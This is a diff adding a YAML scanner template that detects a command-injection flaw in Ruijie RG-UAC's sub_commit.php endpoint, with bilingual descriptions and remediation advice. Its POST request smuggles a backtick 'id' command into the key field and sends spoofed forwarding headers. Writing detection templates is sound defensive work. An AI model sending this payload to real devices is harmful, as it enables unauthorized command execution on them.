@@ -1,0 +1,81 @@
+Checked: false
+Id: 0
+VulnIde: vuln-Tss-0448
+CVEId: ""
+PrivilegeVuln: 0
+ScanCategory: web
+DetectMethod: real-poc
+Enabled: true
+Level: critical
+RequestConfigs:
+  - Method: POST
+    Url: /view/vpn/autovpn/sub_commit.php?action=delete
+    Headers: |-
+      Sec-GPC: 1
+      Cookie: PHPSESSID=ebd507c9bc5a4293c3e5e596f37157bf
+      X-Forwarded-For: 0000:0000:0000::0000
+      X-Originating-IP: 0000:0000:0000::0000
+      X-Remote-IP: 0000:0000:0000::0000
+      X-Remote-Addr: 0000:0000:0000::0000
+      Content-Type: application/x-www-form-urlencoded
+    PostData: key=`id+>3.txt`
+    AdditionalParams: ""
+    Remark: 探测请求（已归一化：去掉硬编码主机与浏览器噪声头）
+    ExecuteCondition: ""
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -1
+    Target: body
+    Condition: contains_any
+    Content: |-
+      uid=
+      gid=
+    Logic: ""
+    SpecialRules: []
+TestDepth: single-domain
+Verification: unverified
+Confidence: 65
+Author: TestSecScan
+CweId: CWE-78
+CvssScore: "9.8"
+Fingerprint: ""
+Lang:
+  - php
+Tech:
+  - ruijie
+Tags:
+  - rce
+TagStatus: auto
+TagSource: auto
+CvssVector: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: 锐捷RG-UAC统一上网行为管理审计系统sub_commit.php存在远程代码执行
+    Description: |-
+      锐捷RG-UAC中存在命令执行漏洞，应用程序管理网关后端/view/vpn/autovpn/sub_commit.php接口。攻击者可以执行任意命令来控制服务器权限。
+      载荷里执行的是 `id` 命令输出（uid=/gid=），响应体出现其输出特征即判定——命令执行结果回显是硬证据。
+      回显特征较短，若页面本身含相同字样可能误报（请人工复核命中证据）；目标禁用该命令/无回显时应改用反连（oob）类模版。
+    Solution: 禁止把用户输入拼接进命令执行函数（`system/exec/ProcessBuilder`）；使用参数数组形式调用、对输入做白名单校验；Web 进程降权运行。
+    AffectedProducts: 指纹：app="Ruijie-RG-UAC"
+  en:
+    Name: Remote Code Execution in sub_commit.php of Ruijie RG-UAC Unified Internet Behavior Management and Audit System
+    Description: |-
+      Ruijie RG-UAC contains a command execution vulnerability in the /view/vpn/autovpn/sub_commit.php interface on the backend of the application management gateway. Attackers can execute arbitrary commands to take control of the server.
+      The payload executes the `id` command (uid=/gid=); a match is declared when the response body shows markers of its output — echoed command execution results are hard evidence.
+      The echo markers are short; if the page itself contains the same text, false positives are possible (please manually review the match evidence); when the target disables the command or there is no echo, switch to an out-of-band (OOB) template instead.
+    Solution: Do not concatenate user input into command execution functions (`system/exec/ProcessBuilder`); invoke commands in argument-array form and validate input against a whitelist; run the web process with reduced privileges.
+    AffectedProducts: 'Fingerprint: app="Ruijie-RG-UAC"'
+PocType: yaml
+AddTime: 2026-09-20T00:00:00+08:00
+References: https://github.com/dontian122/POC
+TestConfig:
+  RequestSource: ""
+  ForceHttps: false
+  EngineNode: ""
+  RequestData: ""
+  ResponseData: ""
+PocNum: 1
+SearchText: ""
+Hash: ""
+Vip: 0
